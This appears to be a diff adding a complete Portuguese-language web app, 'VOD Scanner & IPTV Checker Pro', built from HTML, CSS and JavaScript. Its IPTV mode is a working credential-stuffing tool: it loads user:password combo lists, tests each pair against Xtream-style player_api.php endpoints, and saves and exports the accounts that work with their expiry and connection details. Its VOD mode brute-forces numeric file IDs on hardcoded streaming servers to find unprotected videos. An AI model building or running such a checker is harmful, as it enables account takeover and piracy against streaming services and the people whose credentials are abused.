@@ -1,0 +1,620 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <title>VOD Scanner & IPTV Checker Pro</title>
+  <style>
+    :root {
+      --bg: #09020f;
+      --panel: rgba(25, 8, 45, 0.92);
+      --purple: #9d4edd;
+      --purple-2: #c77dff;
+      --purple-3: #5a189a;
+      --cyan: #64dfdf;
+      --green: #2ecc71;
+      --red: #ff5c8a;
+      --yellow: #ffd166;
+      --text: #f4eaff;
+      --muted: #b99ad6;
+      --border: rgba(199, 125, 255, 0.25);
+      --radius: 16px;
+    }
+
+    * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+
+    body {
+      margin: 0;
+      min-height: 100vh;
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      color: var(--text);
+      background: #050008;
+      background-image: 
+        radial-gradient(circle at 0% 0%, rgba(157, 78, 221, 0.15) 0%, transparent 50%),
+        radial-gradient(circle at 100% 100%, rgba(100, 223, 223, 0.05) 0%, transparent 50%);
+      line-height: 1.4;
+      overflow-x: hidden;
+    }
+
+    .app-header {
+      background: rgba(15, 5, 30, 0.95);
+      backdrop-filter: blur(12px);
+      border-bottom: 1px solid var(--border);
+      padding: 14px 20px;
+      position: sticky;
+      top: 0;
+      z-index: 1000;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .logo { font-size: 1.1rem; font-weight: 900; background: linear-gradient(90deg, var(--purple-2), var(--cyan)); -webkit-background-clip: text; color: transparent; letter-spacing: -0.5px; }
+
+    .container { padding: 12px; max-width: 1200px; margin: 0 auto; }
+
+    .card {
+      background: var(--panel);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      padding: 16px;
+      margin-bottom: 16px;
+      box-shadow: 0 10px 40px rgba(0,0,0,0.4);
+    }
+
+    .stats-row {
+      display: grid;
+      grid-template-columns: repeat(2, 1fr);
+      gap: 10px;
+      margin-bottom: 12px;
+    }
+
+    @media (min-width: 768px) { .stats-row { grid-template-columns: repeat(4, 1fr); } }
+
+    .stat-item {
+      background: rgba(255,255,255,0.03);
+      padding: 12px;
+      border-radius: 12px;
+      text-align: center;
+      border: 1px solid rgba(199, 125, 255, 0.1);
+    }
+
+    .stat-val { font-size: 1.4rem; font-weight: 800; display: block; }
+    .stat-lbl { font-size: 0.7rem; text-transform: uppercase; color: var(--muted); letter-spacing: 1px; margin-top: 4px; display: block; }
+
+    .tabs { display: flex; border-bottom: 1px solid var(--border); margin: -16px -16px 16px -16px; }
+    .tab { flex: 1; padding: 14px; text-align: center; font-size: 0.85rem; font-weight: 700; color: var(--muted); cursor: pointer; transition: 0.2s; }
+    .tab.active { color: var(--purple-2); border-bottom: 3px solid var(--purple-2); background: rgba(199, 125, 255, 0.05); }
+
+    label { display: block; font-size: 0.8rem; font-weight: 700; margin: 12px 0 6px; color: var(--purple-2); }
+
+    input, select, textarea {
+      width: 100%;
+      background: rgba(0,0,0,0.3);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 10px;
+      color: #fff;
+      font-size: 0.9rem;
+      outline: none;
+    }
+
+    input:focus { border-color: var(--purple); box-shadow: 0 0 0 3px rgba(157, 78, 221, 0.15); }
+
+    .grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+    .grid-3 { display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px; }
+
+    .btn {
+      padding: 12px;
+      border-radius: 10px;
+      border: none;
+      font-weight: 800;
+      font-size: 0.85rem;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      transition: 0.2s;
+      width: 100%;
+    }
+
+    .btn-main { background: linear-gradient(135deg, var(--purple-3), var(--purple)); color: white; }
+    .btn-sec { background: rgba(255,255,255,0.08); color: white; border: 1px solid var(--border); }
+    .btn-stop { background: rgba(255, 92, 138, 0.2); color: var(--red); border: 1px solid rgba(255, 92, 138, 0.3); }
+    .btn-hit { background: rgba(46, 204, 113, 0.2); color: #2ecc71; border: 1px solid rgba(46, 204, 113, 0.3); }
+
+    .btn:active { transform: scale(0.97); opacity: 0.8; }
+    .btn:disabled { opacity: 0.4; cursor: not-allowed; }
+
+    .progress-box { height: 8px; background: rgba(255,255,255,0.05); border-radius: 20px; overflow: hidden; margin: 16px 0; border: 1px solid rgba(199, 125, 255, 0.1); }
+    .progress-fill { height: 100%; width: 0%; background: linear-gradient(90deg, var(--purple), var(--cyan)); transition: width 0.3s ease; }
+
+    .status-msg { font-size: 0.75rem; color: var(--muted); text-align: center; margin-bottom: 12px; }
+
+    .hit-item {
+      background: rgba(255,255,255,0.03);
+      border-radius: 12px;
+      padding: 12px;
+      margin-bottom: 10px;
+      border: 1px solid var(--border);
+      border-left: 4px solid var(--green);
+    }
+
+    .hit-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 8px; }
+    .hit-title { font-weight: 800; color: #fff; font-size: 0.9rem; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; max-width: 70%; }
+    .hit-badge { padding: 3px 6px; border-radius: 5px; font-size: 0.65rem; font-weight: 800; background: rgba(46, 204, 113, 0.15); color: #2ecc71; border: 1px solid rgba(46, 204, 113, 0.3); }
+
+    .hit-details { display: grid; grid-template-columns: 1fr 1fr; gap: 5px; font-size: 0.75rem; color: var(--muted); }
+    .hit-details b { color: var(--purple-2); }
+
+    .log-container {
+      height: 120px;
+      background: #000;
+      border-radius: 12px;
+      padding: 10px;
+      font-family: monospace;
+      font-size: 0.7rem;
+      overflow-y: auto;
+      color: #777;
+      border: 1px solid var(--border);
+      margin-top: 10px;
+    }
+
+    #audio-gate {
+      position: fixed;
+      inset: 0;
+      background: rgba(5,0,8,0.95);
+      z-index: 2000;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 30px;
+      text-align: center;
+    }
+
+    .hidden { display: none !important; }
+
+    .floating-actions {
+      display: grid;
+      grid-template-columns: repeat(2, 1fr);
+      gap: 8px;
+      margin-bottom: 12px;
+    }
+    @media (min-width: 600px) { .floating-actions { grid-template-columns: repeat(4, 1fr); } }
+
+    .combo-area {
+      background: rgba(0,0,0,0.2);
+      border: 1px dashed var(--border);
+      border-radius: 10px;
+      padding: 15px;
+      text-align: center;
+      margin-top: 10px;
+    }
+  </style>
+</head>
+<body>
+
+  <div id="audio-gate">
+    <div style="font-size: 1.5rem; font-weight: 900; margin-bottom: 10px; color: var(--purple-2);">VOD & IPTV PRO</div>
+    <p style="color: var(--muted); margin-bottom: 30px;">Clique para carregar o aplicativo completo e ativar os sons.</p>
+    <button class="btn btn-main" style="max-width: 300px;" onclick="unlockApp()">Entrar no App</button>
+  </div>
+
+  <header class="app-header">
+    <div class="logo">VOD SCANNER & IPTV CHECKER</div>
+    <div id="scan-indicator" style="width: 10px; height: 10px; border-radius: 50%; background: #34495e;"></div>
+  </header>
+
+  <main class="container">
+    <div class="stats-row">
+      <div class="stat-item"><span class="stat-val" id="stat-tested">0</span><span class="stat-lbl">Testados</span></div>
+      <div class="stat-item"><span class="stat-val" style="color: var(--green);" id="stat-hits">0</span><span class="stat-lbl">Hits</span></div>
+      <div class="stat-item"><span class="stat-val" style="color: var(--red);" id="stat-errors">0</span><span class="stat-lbl">Falhas</span></div>
+      <div class="stat-item"><span class="stat-val" id="stat-percent">0%</span><span class="stat-lbl">Progresso</span></div>
+    </div>
+
+    <div class="card">
+      <div class="tabs">
+        <div class="tab active" id="tab-btn-scan" onclick="showTab('scan')">CONFIGURAR</div>
+        <div class="tab" id="tab-btn-hits" onclick="showTab('hits')">HITS (<span id="hit-count-badge">0</span>)</div>
+      </div>
+
+      <div id="view-scan">
+        <label>Modo de Operação</label>
+        <select id="opMode" onchange="toggleOpMode()">
+          <option value="vod_range">VOD Scanner (Range Numérico)</option>
+          <option value="vod_combo">VOD Scanner (Lista Combo.txt)</option>
+          <option value="iptv_checker">IPTV Checker (usuario:senha)</option>
+        </select>
+
+        <label>Servidor / DNS</label>
+        <select id="baseUrl" onchange="toggleCustomUrl()">
+          <option value="http://play.dnsrot.vip">http://play.dnsrot.vip</option>
+          <option value="http://89.187.178.95:7878/download_vod_content/">http://89.187.178.95:7878</option>
+          <option value="http://152.233.23.79:34871/s3v3/0-uncategorized/">http://152.233.23.79:34871</option>
+          <option value="custom">Inserir Manualmente...</option>
+        </select>
+        <input id="customUrl" type="url" placeholder="http://dns-ou-servidor.com" class="hidden" style="margin-top: 10px;" />
+
+        <div id="box-range">
+          <div class="grid-2">
+            <div>
+              <label>ID Inicial</label>
+              <input id="startId" type="number" value="48190" />
+            </div>
+            <div>
+              <label>ID Terminal</label>
+              <input id="endId" type="number" value="48300" />
+            </div>
+          </div>
+        </div>
+
+        <div id="box-combo" class="hidden">
+          <label id="combo-label">Lista Combo (.txt)</label>
+          <div class="combo-area">
+            <div id="combo-info" style="font-size: 0.75rem; color: var(--muted); margin-bottom: 10px;">Nenhuma lista carregada</div>
+            <button class="btn btn-sec" onclick="document.getElementById('combo-file').click()">Carregar Arquivo</button>
+            <input type="file" id="combo-file" class="hidden" accept=".txt" onchange="handleComboFile(event)" />
+          </div>
+        </div>
+
+        <div class="grid-3" id="box-vod-opts">
+          <div>
+            <label>Extensão</label>
+            <select id="extType">
+              <option value="mp4" selected>mp4</option>
+              <option value="m3u8">m3u8</option>
+              <option value="ts">ts</option>
+            </select>
+          </div>
+          <div>
+            <label>Zeros (Pad)</label>
+            <select id="padding">
+              <option value="0">Nenhum</option>
+              <option value="1">1</option>
+              <option value="2">2</option>
+              <option value="3">3</option>
+              <option value="4">4</option>
+              <option value="5">5</option>
+            </select>
+          </div>
+          <div>
+            <label>Threads</label>
+            <input id="threads" type="number" value="5" min="1" max="20" />
+          </div>
+        </div>
+
+        <div class="progress-box"><div id="progress-bar" class="progress-fill"></div></div>
+        <div id="status-msg" class="status-msg">Pronto para iniciar</div>
+
+        <div class="grid-2" style="margin-top: 10px; gap: 10px;">
+          <button id="btn-start" class="btn btn-main" onclick="startProcess()">INICIAR</button>
+          <button id="btn-stop" class="btn btn-stop" onclick="stopProcess()" disabled>PARAR</button>
+        </div>
+        <button id="btn-test" class="btn btn-sec" style="margin-top: 10px;" onclick="testSingle()">TESTAR 48202.MP4</button>
+      </div>
+
+      <div id="view-hits" class="hidden">
+        <div style="font-size: 0.7rem; color: var(--muted); margin-bottom: 10px; text-align: center;">Mostrando os últimos 5 hits. Use os botões para exportar a lista completa.</div>
+        
+        <div class="floating-actions">
+          <button class="btn btn-hit" onclick="exportM3U()">M3U</button>
+          <button class="btn btn-hit" onclick="exportTXT()">TXT</button>
+          <button class="btn btn-sec" onclick="importHits()">Importar</button>
+          <button class="btn btn-stop" onclick="clearHits()">Limpar</button>
+        </div>
+
+        <input type="file" id="hits-import" class="hidden" accept=".txt" onchange="handleImport(event)" />
+
+        <div id="hits-container">
+          <div style="text-align:center; padding:30px; color:#555;">Nenhum hit encontrado</div>
+        </div>
+      </div>
+    </div>
+
+    <div class="card">
+      <label>Log de Atividade</label>
+      <div id="log-view" class="log-container">Aguardando...</div>
+    </div>
+  </main>
+
+  <script>
+    let scanning = false;
+    let stopRequested = false;
+    let hits = JSON.parse(localStorage.getItem('ultimate_hits_v2') || '[]');
+    let audioCtx = null;
+    let comboList = [];
+    let state = { tested: 0, errors: 0 };
+
+    function unlockApp() {
+      audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+      document.getElementById('audio-gate').classList.add('hidden');
+      updateUI();
+    }
+
+    function beep(freq, duration, vol) {
+      if (!audioCtx) return;
+      const osc = audioCtx.createOscillator();
+      const gain = audioCtx.createGain();
+      osc.connect(gain); gain.connect(audioCtx.destination);
+      gain.gain.value = vol; osc.frequency.value = freq;
+      osc.type = 'sine'; osc.start();
+      setTimeout(() => osc.stop(), duration);
+    }
+
+    function playHitSound() { beep(880, 150, 0.2); }
+    function playEndSound() { beep(523, 150, 0.2); setTimeout(() => beep(659, 150, 0.2), 150); setTimeout(() => beep(783, 300, 0.2), 300); }
+
+    function showTab(tab) {
+      document.getElementById('view-scan').classList.toggle('hidden', tab !== 'scan');
+      document.getElementById('view-hits').classList.toggle('hidden', tab !== 'hits');
+      document.getElementById('tab-btn-scan').classList.toggle('active', tab === 'scan');
+      document.getElementById('tab-btn-hits').classList.toggle('active', tab === 'hits');
+    }
+
+    function toggleOpMode() {
+      const mode = document.getElementById('opMode').value;
+      document.getElementById('box-range').classList.toggle('hidden', mode !== 'vod_range');
+      document.getElementById('box-combo').classList.toggle('hidden', mode === 'vod_range');
+      document.getElementById('box-vod-opts').classList.toggle('hidden', mode === 'iptv_checker');
+      document.getElementById('btn-test').classList.toggle('hidden', mode === 'iptv_checker');
+      if (mode === 'iptv_checker') document.getElementById('combo-label').innerText = 'Lista de Contas (usuario:senha)';
+      else document.getElementById('combo-label').innerText = 'Lista de IDs VOD (.txt)';
+    }
+
+    function toggleCustomUrl() {
+      document.getElementById('customUrl').classList.toggle('hidden', document.getElementById('baseUrl').value !== 'custom');
+    }
+
+    function handleComboFile(e) {
+      const file = e.target.files[0];
+      if (!file) return;
+      const reader = new FileReader();
+      reader.onload = function(e) {
+        comboList = e.target.result.split(/\r?\n/).map(l => l.trim()).filter(l => l !== "");
+        document.getElementById('combo-info').innerText = `${comboList.length} itens carregados.`;
+        log(`${comboList.length} itens carregados.`);
+      };
+      reader.readAsText(file);
+    }
+
+    function log(msg, color = '#777') {
+      const logView = document.getElementById('log-view');
+      const time = new Date().toLocaleTimeString();
+      logView.innerHTML = `<div><span style="color:#444">[${time}]</span> <span style="color:${color}">${msg}</span></div>` + logView.innerHTML;
+      if (logView.children.length > 50) logView.lastElementChild.remove();
+    }
+
+    function updateUI() {
+      document.getElementById('stat-hits').innerText = hits.length;
+      document.getElementById('hit-count-badge').innerText = hits.length;
+      renderHits();
+    }
+
+    function renderHits() {
+      const container = document.getElementById('hits-container');
+      const displayHits = hits.slice(0, 5);
+      if (displayHits.length === 0) {
+        container.innerHTML = '<div style="text-align:center; padding:30px; color:#555;">Nenhum hit encontrado</div>';
+        return;
+      }
+      container.innerHTML = displayHits.map(h => {
+        if (h.type === 'iptv') {
+          const exp = h.info.exp_date ? new Date(parseInt(h.info.exp_date) * 1000).toLocaleDateString('pt-BR') : 'Ilimitada';
+          return `<div class="hit-item"><div class="hit-header"><span class="hit-title">${h.user}:${h.pass}</span><span class="hit-badge">IPTV</span></div><div class="hit-details"><div><b>Expira:</b> ${exp}</div><div><b>Cons:</b> ${h.info.active_cons}/${h.info.max_connections}</div><div><b>DNS:</b> ${h.dns.split('//')[1]}</div><div><b>Status:</b> ${h.info.status || 'Active'}</div></div></div>`;
+        } else {
+          return `<div class="hit-item"><div class="hit-header"><span class="hit-title">${h.id}</span><span class="hit-badge">VOD</span></div><div class="hit-details" style="grid-template-columns: 1fr;"><div style="word-break: break-all;"><b>URL:</b> ${h.url}</div></div><button class="btn btn-sec" style="margin-top:8px; padding:5px; font-size:0.7rem;" onclick="window.open('${h.url}')">Abrir</button></div>`;
+        }
+      }).join('');
+    }
+
+    async function checkUrl(url) {
+      try {
+        const ctrl = new AbortController();
+        const tid = setTimeout(() => ctrl.abort(), 6000);
+        const res = await fetch(url, { method: 'HEAD', signal: ctrl.signal });
+        clearTimeout(tid);
+        return res.ok || res.status === 206;
+      } catch (e) { return false; }
+    }
+
+    async function checkIptv(dns, user, pass) {
+      const url = `${dns}/player_api.php?username=${encodeURIComponent(user)}&password=${encodeURIComponent(pass)}`;
+      try {
+        const ctrl = new AbortController();
+        const tid = setTimeout(() => ctrl.abort(), 8000);
+        const res = await fetch(url, { signal: ctrl.signal });
+        clearTimeout(tid);
+        if (!res.ok) return null;
+        const data = await res.json();
+        return (data && data.user_info && data.user_info.auth === 1) ? data.user_info : null;
+      } catch (e) { return null; }
+    }
+
+    async function startProcess() {
+      if (scanning) return;
+      const mode = document.getElementById('opMode').value;
+      let items = [];
+      if (mode === 'vod_range') {
+        const s = parseInt(document.getElementById('startId').value);
+        const e = parseInt(document.getElementById('endId').value);
+        for (let i = s; i <= e; i++) items.push(i);
+      } else {
+        if (!comboList.length) return alert('Carregue um arquivo .txt!');
+        items = [...comboList];
+      }
+      let base = document.getElementById('baseUrl').value;
+      if (base === 'custom') base = document.getElementById('customUrl').value;
+      if (!base.startsWith('http')) base = 'http://' + base;
+      scanning = true; stopRequested = false; state = { tested: 0, errors: 0 };
+      document.getElementById('btn-start').disabled = true; document.getElementById('btn-stop').disabled = false;
+      document.getElementById('scan-indicator').style.background = '#2ecc71';
+      log(`Iniciando ${mode}...`, 'var(--purple-2)');
+      const total = items.length;
+      let currentIndex = 0;
+      const threads = parseInt(document.getElementById('threads').value) || 3;
+      const workers = [];
+      for (let i = 0; i < threads; i++) {
+        workers.push((async () => {
+          while (currentIndex < total && !stopRequested) {
+            const item = items[currentIndex++];
+            if (mode === 'iptv_checker') {
+              const [user, pass] = item.split(':');
+              if (!user || !pass) { state.tested++; continue; }
+              const info = await checkIptv(base.endsWith('/') ? base.slice(0,-1) : base, user, pass);
+              state.tested++;
+              if (info) {
+                if (!hits.some(h => h.user === user && h.dns === base)) {
+                  hits.unshift({ type: 'iptv', user, pass, dns: base, info, date: new Date().toISOString() });
+                  localStorage.setItem('ultimate_hits_v2', JSON.stringify(hits));
+                  playHitSound(); log(`HIT IPTV: ${user}`, '#2ecc71'); updateUI();
+                }
+              } else state.errors++;
+            } else {
+              const pad = parseInt(document.getElementById('padding').value);
+              const ext = document.getElementById('extType').value;
+              const idStr = (mode === 'vod_range' && pad > 0) ? String(item).padStart(pad, '0') : String(item);
+              const url = (base.endsWith('/') ? base : base + '/') + idStr + '.' + ext;
+              const ok = await checkUrl(url);
+              state.tested++;
+              if (ok) {
+                if (!hits.some(h => h.url === url)) {
+                  hits.unshift({ type: 'vod', id: idStr, url, date: new Date().toISOString() });
+                  localStorage.setItem('ultimate_hits_v2', JSON.stringify(hits));
+                  playHitSound(); log(`HIT VOD: ${idStr}`, '#2ecc71'); updateUI();
+                }
+              } else state.errors++;
+            }
+            const pct = Math.floor((state.tested / total) * 100);
+            document.getElementById('progress-bar').style.width = pct + '%';
+            document.getElementById('stat-tested').innerText = state.tested;
+            document.getElementById('stat-errors').innerText = state.errors;
+            document.getElementById('stat-percent').innerText = pct + '%';
+            document.getElementById('status-msg').innerText = `Testando: ${item} (${pct}%)`;
+          }
+        })());
+      }
+      await Promise.all(workers);
+      scanning = false; document.getElementById('btn-start').disabled = false; document.getElementById('btn-stop').disabled = true;
+      document.getElementById('scan-indicator').style.background = '#34495e';
+      document.getElementById('status-msg').innerText = stopRequested ? 'Interrompido' : 'Finalizado';
+      if (!stopRequested) { playEndSound(); log('Concluído.', '#2ecc71'); }
+    }
+
+    function stopProcess() { stopRequested = true; log('Parando...', 'var(--yellow)'); }
+
+    async function testSingle() {
+      let base = document.getElementById('baseUrl').value === 'custom' ? document.getElementById('customUrl').value : document.getElementById('baseUrl').value;
+      if (!base.startsWith('http')) base = 'http://' + base;
+      const url = (base.endsWith('/') ? base : base + '/') + '48202.mp4';
+      log('Testando 48202.mp4...');
+      const ok = await checkUrl(url);
+      if (ok) {
+        alert('SUCESSO!');
+        if (!hits.some(h => h.url === url)) {
+          hits.unshift({ type: 'vod', id: '48202', url, date: new Date().toISOString() });
+          localStorage.setItem('ultimate_hits_v2', JSON.stringify(hits));
+          playHitSound(); updateUI();
+        }
+      } else alert('FALHA!');
+    }
+
+    function exportM3U() {
+      if (!hits.length) return alert('Sem hits.');
+      let content = "#EXTM3U\n";
+      hits.forEach(h => {
+        if (h.type === 'vod') content += `#EXTINF:-1,VOD ${h.id}\n${h.url}\n`;
+        else content += `#EXTINF:-1,IPTV ${h.user}\n${h.dns}/get.php?username=${h.user}&password=${h.pass}&output=ts\n`;
+      });
+      downloadFile('playlist.m3u', content);
+    }
+
+    function exportTXT() {
+      if (!hits.length) return alert('Sem hits.');
+      let content = "--- RESULTADOS VOD & IPTV ---\n\n";
+      hits.forEach(h => {
+        if (h.type === 'vod') content += `VOD HIT: ${h.id} | URL: ${h.url}\n`;
+        else {
+          const exp = h.info.exp_date ? new Date(parseInt(h.info.exp_date) * 1000).toLocaleDateString('pt-BR') : 'Ilimitada';
+          content += `IPTV HIT: ${h.user}:${h.pass} | DNS: ${h.dns}\nStatus: ${h.info.status} | Expira: ${exp} | Conexões: ${h.info.active_cons}/${h.info.max_connections}\n`;
+        }
+        content += "-----------------------------------\n";
+      });
+      downloadFile('hits_completo.txt', content);
+    }
+
+    function importHits() { document.getElementById('hits-import').click(); }
+
+    function handleImport(e) {
+      const file = e.target.files[0];
+      if (!file) return;
+      const reader = new FileReader();
+      reader.onload = function(e) {
+        const text = e.target.result;
+        const lines = text.split(/\r?\n/);
+        let imported = 0;
+        
+        // Lógica de importação inteligente para o formato do TXT exportado
+        for (let i = 0; i < lines.length; i++) {
+          const line = lines[i];
+          if (line.includes('VOD HIT:')) {
+            const parts = line.split('|');
+            const id = parts[0].split(':')[1].trim();
+            const url = parts[1].split('URL:')[1].trim();
+            if (!hits.some(h => h.url === url)) {
+              hits.unshift({ type: 'vod', id, url, date: new Date().toISOString() });
+              imported++;
+            }
+          } else if (line.includes('IPTV HIT:')) {
+            const parts = line.split('|');
+            const combo = parts[0].split(':')[1].trim() + ':' + parts[0].split(':')[2].trim();
+            const [user, pass] = combo.split(':');
+            const dns = parts[1].split('DNS:')[1].trim();
+            
+            // Busca a próxima linha para pegar os detalhes
+            const details = lines[i+1] || "";
+            let info = { status: 'Active', active_cons: '?', max_connections: '?', exp_date: null };
+            if (details.includes('Status:')) {
+              info.status = details.split('|')[0].split(':')[1].trim();
+              const expStr = details.split('|')[1].split(':')[1].trim();
+              if (expStr !== 'Ilimitada') {
+                const [d, m, y] = expStr.split('/');
+                info.exp_date = Math.floor(new Date(y, m-1, d).getTime() / 1000);
+              }
+              const cons = details.split('|')[2].split(':')[1].trim();
+              info.active_cons = cons.split('/')[0];
+              info.max_connections = cons.split('/')[1];
+            }
+
+            if (!hits.some(h => h.user === user && h.dns === dns)) {
+              hits.unshift({ type: 'iptv', user, pass, dns, info, date: new Date().toISOString() });
+              imported++;
+            }
+          }
+        }
+        
+        localStorage.setItem('ultimate_hits_v2', JSON.stringify(hits));
+        updateUI();
+        log(`${imported} hits importados com sucesso.`);
+      };
+      reader.readAsText(file);
+    }
+
+    function clearHits() {
+      if (confirm('Limpar todos os hits?')) {
+        hits = []; localStorage.setItem('ultimate_hits_v2', JSON.stringify(hits));
+        updateUI(); log('Hits limpos.');
+      }
+    }
+
+    function downloadFile(name, content) {
+      const blob = new Blob([content], { type: 'text/plain' });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement('a');
+      a.href = url; a.download = name; a.click();
+    }
+  </script>
+</body>
+</html>
